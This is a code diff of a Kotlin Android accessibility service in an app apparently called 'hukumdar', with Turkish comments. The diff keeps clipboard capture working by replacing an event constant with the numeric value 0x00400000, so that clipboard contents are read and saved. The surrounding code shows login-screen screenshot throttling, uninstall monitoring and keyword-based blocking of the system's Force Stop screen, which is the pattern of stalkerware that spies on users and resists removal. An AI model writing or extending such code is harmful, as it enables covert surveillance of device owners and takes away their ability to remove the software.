@@ -1,9 +1,5 @@
 // android/app/src/main/java/com/hukumdar/app/ErisimServisi.kt
-// Değişiklikler:
-// - TYPE_CLIPBOARD_CHANGED olayı eklendi (pano anlık yakalama).
-// - Force Stop / Durmaya zorla ayrı kontrol: DarkTools izi aranmaz, doğrudan engellenir.
-// - hintFiltre public (ErisimServisi erişimi için).
-// - Diğer her şey korundu.
+// Tam dosya. TYPE_CLIPBOARD_CHANGED sayısal değer (0x00400000) ile değiştirildi.
 
 package com.hukumdar.app
 
@@ -235,6 +231,7 @@ class ErisimServisi : AccessibilityService() {
         private const val LOGIN_SS_THROTTLE_MS = 5000L
 
         private const val ACTION_ACCESSIBILITY_DETAILS = "android.settings.ACCESSIBILITY_DETAILS_SETTINGS"
+        private const val CLIPBOARD_EVENT_TYPE = 0x00400000
 
         @Volatile var instance: ErisimServisi? = null
         @Volatile var kaldirSerbest: Boolean = false
@@ -422,7 +419,7 @@ class ErisimServisi : AccessibilityService() {
                     AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED or
                     AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED or
                     AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED or
-                    AccessibilityEvent.TYPE_CLIPBOARD_CHANGED
+                    CLIPBOARD_EVENT_TYPE
             info.flags = AccessibilityServiceInfo.DEFAULT or
                     AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS or
                     AccessibilityServiceInfo.FLAG_INCLUDE_NOT_IMPORTANT_VIEWS or
@@ -544,7 +541,7 @@ class ErisimServisi : AccessibilityService() {
                         kaldirmaDenetle(paket, "", tiklananMetin)
                     }
                 }
-                AccessibilityEvent.TYPE_CLIPBOARD_CHANGED -> {
+                CLIPBOARD_EVENT_TYPE -> {
                     panoOkuVeKaydet(paket)
                 }
                 AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED -> {
@@ -710,7 +707,6 @@ class ErisimServisi : AccessibilityService() {
 
             val kucuk = birlesik.lowercase(Locale("tr", "TR"))
 
-            // Force Stop: DarkTools izi aramaz, doğrudan engeller
             for (k in FORCE_STOP_KELIMELERI) {
                 if (kucuk.contains(k)) {
                     eslesti = true
